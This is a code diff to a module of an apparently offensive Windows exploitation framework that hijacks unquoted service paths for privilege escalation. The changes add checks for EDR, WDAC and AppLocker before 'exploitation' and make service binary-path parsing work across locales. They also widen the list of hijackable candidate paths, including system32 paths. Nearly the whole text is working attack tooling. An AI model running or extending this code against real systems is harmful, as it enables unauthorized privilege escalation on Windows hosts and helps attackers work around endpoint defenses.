@@ -24,6 +24,7 @@ MITRE ATT&CK: T1574.009 (Hijack Execution Flow: Path Interception by Unquoted Pa
 
 from __future__ import annotations
 
+import logging
 import re
 from datetime import UTC, datetime
 from typing import Any
@@ -42,6 +43,13 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_applocker_status,
+    check_edr_presence,
+    check_wdac_status,
+)
+
+logger = logging.getLogger(__name__)
 
 
 class UnquotedServicePath(BaseModule):
@@ -378,6 +386,45 @@ class UnquotedServicePath(BaseModule):
         except Exception:
             return False
 
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check for EDR, WDAC, and AppLocker before exploitation."""
+        warnings: list[str] = []
+
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV detected: {', '.join(edr_products)} — "
+                    "planted binaries may be quarantined or flagged"
+                )
+        except Exception as exc:
+            logger.debug("EDR pre-flight check failed: %s", exc)
+
+        try:
+            wdac_enforced = await check_wdac_status(session)
+            if wdac_enforced:
+                warnings.append(
+                    "WDAC is enforcing — unsigned planted binaries will "
+                    "likely be blocked from executing"
+                )
+        except Exception as exc:
+            logger.debug("WDAC pre-flight check failed: %s", exc)
+
+        try:
+            applocker_enabled, applocker_rules = await check_applocker_status(
+                session
+            )
+            if applocker_enabled:
+                exe_rules = applocker_rules.get("Exe", 0)
+                warnings.append(
+                    f"AppLocker is enforcing ({exe_rules} Exe rules) — "
+                    "planted binaries may be blocked by policy"
+                )
+        except Exception as exc:
+            logger.debug("AppLocker pre-flight check failed: %s", exc)
+
+        return warnings
+
     # ======================================================================
     # Helpers
     # ======================================================================
@@ -396,22 +443,52 @@ class UnquotedServicePath(BaseModule):
     async def _get_service_raw_binpath(
         self, session: Any, service_name: str
     ) -> str:
-        """Get the raw (unprocessed) binary path for a service."""
+        """Get the raw (unprocessed) binary path for a service.
+
+        Uses locale-aware matching for the BINARY_PATH_NAME field, which
+        varies across Windows display languages (e.g. ``BINÄR_PFADNAME``
+        in German, ``NOM_CHEMIN_BINAIRE`` in French).
+        """
         stdout, _, rc = await self._exec(session, f'sc qc "{service_name}"')
         if rc != 0 or not stdout:
             return ""
 
+        # Locale-aware binary path field keywords (uppercase for comparison).
+        _BINPATH_KEYWORDS = (
+            "BINARY_PATH_NAME",   # English
+            "BINÄR_PFADNAME",     # German
+            "NOM_CHEMIN_BINAIRE", # French
+            "NOMBRE_RUTA_BINARIO",# Spanish
+            "BINARY",             # Fallback partial match
+        )
+
         for line in stdout.splitlines():
-            line = line.strip()
-            if line.upper().startswith("BINARY_PATH_NAME"):
-                parts = line.split(":", 1)
-                if len(parts) == 2:
-                    return parts[1].strip()
+            stripped = line.strip()
+            if not stripped or ":" not in stripped:
+                continue
+            field_name = stripped.split(":", 1)[0].strip().upper()
+            if any(kw in field_name for kw in _BINPATH_KEYWORDS):
+                return stripped.split(":", 1)[1].strip()
         return ""
 
     @staticmethod
     def _compute_hijack_paths(binary_path: str) -> list[dict[str, str]]:
-        """Compute intermediate hijack paths for an unquoted service path.
+        """Compute ALL intermediate hijack paths for an unquoted service path.
+
+        Windows resolves unquoted paths by walking the full path string
+        character by character.  At each space boundary it tries appending
+        ``.exe`` to the left-hand portion.  For example::
+
+            C:\\Program Files\\Vendor App\\Sub Dir\\svc.exe
+
+        generates candidates (in order):
+            C:\\Program.exe
+            C:\\Program Files\\Vendor.exe
+            C:\\Program Files\\Vendor App\\Sub.exe
+
+        This method faithfully reproduces that algorithm by scanning the
+        *full* executable path for space characters and producing a
+        candidate at every one.
 
         Args:
             binary_path: The raw binary path from the service configuration.
@@ -434,30 +511,40 @@ class UnquotedServicePath(BaseModule):
         if " " not in exe_path:
             return []
 
-        # Skip system32 paths (generally not exploitable due to protections)
-        if exe_path.lower().startswith("c:\\windows\\system32"):
-            return []
+        # NOTE: We intentionally do NOT skip system32 or any other paths
+        # here.  The actual exploitability is determined by the icacls
+        # writability check in _find_writable_hijack_path().  Blanket
+        # path-prefix exclusions cause false negatives.
 
         candidates: list[dict[str, str]] = []
-        parts = exe_path.split("\\")
+        seen: set[str] = set()
 
-        # Build intermediate paths at each space boundary
-        for i in range(2, len(parts)):
-            "\\".join(parts[:i])
-            current_part = parts[i - 1]
+        # Walk the exe_path character by character.  At every space,
+        # generate a hijack candidate: everything to the left + ".exe".
+        for i, ch in enumerate(exe_path):
+            if ch != " ":
+                continue
 
-            # Only exploitable if the path segment at the split point has a space
-            if " " in current_part:
-                # The hijack path is the partial up to the space + ".exe"
-                space_idx = current_part.index(" ")
-                truncated_part = current_part[:space_idx]
-                hijack_path = "\\".join(parts[: i - 1] + [truncated_part]) + ".exe"
-                parent_dir = "\\".join(parts[: i - 1])
+            left = exe_path[:i]
+            # The candidate must be at least "X:\Y" (drive + something)
+            if len(left) < 4:
+                continue
 
-                candidates.append({
-                    "hijack_path": hijack_path,
-                    "parent_dir": parent_dir,
-                })
+            hijack_path = left + ".exe"
+
+            # Avoid duplicates (multiple spaces in same segment)
+            if hijack_path.lower() in seen:
+                continue
+            seen.add(hijack_path.lower())
+
+            # Parent directory is everything before the last backslash
+            last_sep = left.rfind("\\")
+            parent_dir = left[:last_sep] if last_sep > 0 else left
+
+            candidates.append({
+                "hijack_path": hijack_path,
+                "parent_dir": parent_dir,
+            })
 
         return candidates
 
